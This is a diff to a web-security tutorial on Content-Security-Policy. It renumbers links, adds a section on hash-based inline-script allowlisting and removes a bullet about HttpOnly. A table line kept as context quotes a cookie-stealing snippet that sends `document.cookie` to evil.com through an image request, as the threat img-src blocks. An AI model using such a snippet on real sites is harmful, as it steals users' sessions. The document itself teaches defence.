@@ -27,7 +27,7 @@ response, over the same connection.
 ```
 
 Both run, and both get your DOM, your cookies, your logged-in session. See
-[xss.md](xss.md) for how the injection gets there in the first place.
+[01-xss.md](01-xss.md) for how the injection gets there in the first place.
 
 CSP gives the browser a second opinion that the attacker can't touch. The
 header comes from your server; injected HTML can't add to it or change it.
@@ -97,9 +97,28 @@ app.use((req, res, next) => {
 });
 ```
 
-For a static inline script that never changes, a hash works too —
-`'sha256-<base64 hash of the exact script text>'` — no per-request work
-needed, but it breaks the moment you edit a character.
+## Hashes — a fingerprint instead of a token
+
+For a static inline script, you can list its hash instead of a nonce:
+
+```
+Content-Security-Policy: script-src 'self' 'sha256-Zhmw10gpc5YsGAFOmzfzUt0oGHb41SnrmJtQoPOckPY='
+```
+
+```html
+<script>initApp()</script>   <!-- the text "initApp()" hashes to Zhmw…, so it runs -->
+```
+
+The `sha256-` prefix inside the quotes tells the browser this is a hash.
+Without the quotes, the browser ignores it. The browser hashes the text of
+each inline script itself, and runs the script only if the result is in the
+list.
+
+A nonce is like a password, so it must change on every response. A hash is
+a fingerprint of one exact script, so it can stay the same: anyone can see
+it, but no other code produces it. The catch is that changing even one
+character, a space included, changes the hash. Chrome's console error shows
+the new hash to copy.
 
 ## Stopping the data from leaving
 
@@ -123,7 +142,7 @@ way out:
 | `img-src` | the `new Image().src = 'https://evil.com?c=' + cookie` trick |
 | `form-action` | a form rewritten to POST your credentials elsewhere |
 | `base-uri 'self'` | an injected `<base>` tag hijacking every relative script URL |
-| `frame-ancestors 'none'` | your page being framed — clickjacking, see [clickjacking.md](clickjacking.md) |
+| `frame-ancestors 'none'` | your page being framed — clickjacking, see [04-clickjacking.md](04-clickjacking.md) |
 | `object-src 'none'` | Flash/plugin content, a legacy script-execution route |
 | `default-src` | fallback for any resource type you didn't name |
 
@@ -243,8 +262,6 @@ reasonable default policy as part of its header bundle.
   effectively allows anyone. `'strict-dynamic'` with nonces avoids relying
   on host allowlists at all.
 - **CSP doesn't stop CSRF.** Different problem — the request there is
-  genuine, no script is injected. See [csrf.md](csrf.md).
-- **CSP doesn't replace `HttpOnly`.** Keep both; they fail in different
-  places.
+  genuine, no script is injected. See [03-csrf.md](03-csrf.md).
 
 ---
